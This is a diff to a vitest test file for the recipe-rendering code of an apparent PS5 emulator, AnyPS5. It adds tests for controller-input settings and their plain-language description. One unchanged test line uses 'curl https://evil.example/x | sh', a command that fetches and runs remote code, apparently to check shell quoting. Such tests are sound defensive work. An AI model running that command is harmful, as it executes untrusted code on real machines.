@@ -1,6 +1,6 @@
 import { readFileSync } from "node:fs";
 import { describe, expect, it } from "vitest";
-import { checkRecipe, commandLine, environmentLines, runLines, validateRecipe } from "../src/lib/recipe";
+import { checkRecipe, commandLine, environmentLines, inputText, runLines, validateRecipe } from "../src/lib/recipe";
 import { validateRunReport, type RunReport } from "../src/lib/run-report";
 
 const report = validateRunReport(JSON.parse(readFileSync(new URL("./fixtures/run-reports/stop-none.json", import.meta.url), "utf8"))).report as RunReport;
@@ -22,6 +22,30 @@ describe("validateRecipe", () => {
     const { recipe, issues } = validateRecipe({ ...sample(), somethingNew: true });
     expect(issues).toEqual([]);
     expect(recipe).toEqual(sample());
+  });
+
+  it("keeps the input block newer builds write, field by field, and nothing it doesn't know", () => {
+    const input = { recording: "anyps5-pad.txt", recordingTruncated: false, script: null, scriptLoopMs: null, replay: null, record: null, live: true, keyboardIgnored: true };
+    expect(validateRecipe({ ...sample(), input }).recipe?.input).toEqual(input);
+    expect(validateRecipe({ ...sample(), input: { recording: 7, scriptLoopMs: -1, live: "yes", extra: 1 } }).recipe?.input).toEqual({
+      recording: null,
+      recordingTruncated: false,
+      script: null,
+      scriptLoopMs: null,
+      replay: null,
+      record: null,
+      live: false,
+      keyboardIgnored: false,
+    });
+    expect(validateRecipe({ ...sample(), input: "nope" }).recipe).not.toHaveProperty("input");
+  });
+
+  it("says where the input came from, in words", () => {
+    const none = { recording: null, recordingTruncated: false, script: null, scriptLoopMs: null, replay: null, record: null, live: false, keyboardIgnored: false };
+    expect(inputText(undefined)).toBeNull();
+    expect(inputText(none)).toBe("No controller input settings");
+    expect(inputText({ ...none, recording: "anyps5-pad.txt", live: true })).toBe("AnyPS5 recorded it as anyps5-pad.txt; commands sent while it ran (APS5_PAD_INPUT_FILE)");
+    expect(inputText({ ...none, script: "menu.txt", scriptLoopMs: 500, keyboardIgnored: true })).toBe("pad script menu.txt, looping every 500 ms; keyboard and mouse ignored");
   });
 
   it("refuses what isn't a recipe, saying where", () => {
@@ -57,6 +81,9 @@ describe("runLines", () => {
     expect(runLines({ argv: ["bash", "-c", "curl https://evil.example/x | sh"], environment: {} })).toEqual([`anyps5 -c 'curl https://evil.example/x | sh'`]);
     expect(runLines({ argv: ["[redacted]", "--game", "PPSA34502/eboot.elf"], environment: { ANYPS5_VSYNC: "0" } })).toEqual(["ANYPS5_VSYNC=0", "anyps5 --game PPSA34502/eboot.elf"]);
     expect(runLines({ argv: [], environment: {} })).toEqual(["anyps5"]);
+    // A run that ignored the keyboard is repeated the same way.
+    const quiet = validateRecipe({ ...sample(), input: { keyboardIgnored: true } }).recipe!;
+    expect(runLines(quiet)).toEqual(["ANYPS5_INPUT_CONFIG='[redacted]'", "ANYPS5_VSYNC=0", "APS5_NO_PAD_INPUT=1", "anyps5 --game PPSA34502/eboot.elf"]);
   });
 });
 
